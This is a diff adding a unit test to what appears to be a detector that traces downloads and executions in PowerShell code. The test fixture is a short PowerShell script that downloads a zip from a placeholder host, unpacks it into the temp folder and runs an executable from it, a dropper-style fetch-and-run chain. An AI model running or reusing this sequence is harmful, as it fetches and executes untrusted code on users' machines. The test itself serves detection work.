@@ -466,3 +466,12 @@ def test_errors_and_labels_never_leave_the_reader():
     events = read("powershell", code)
     assert urls(events, "execute") == ["https://a.example/x"]
     assert not gaps(events)
+
+
+def test_a_temporary_file_that_changes_its_name():
+    code = """$zip = New-TemporaryFile | Rename-Item -NewName { $_ -replace 'tmp$', 'zip' } -PassThru
+Invoke-WebRequest https://a.example/x.zip -OutFile $zip
+$zip | Expand-Archive -DestinationPath $env:TEMP\\t -Force
+& "$env:TEMP\\t\\x.exe" """
+    run = [event for event in ps(code) if event.kind == "execute"]
+    assert [(event.url, event.member) for event in run] == [("https://a.example/x.zip", "x.exe")]
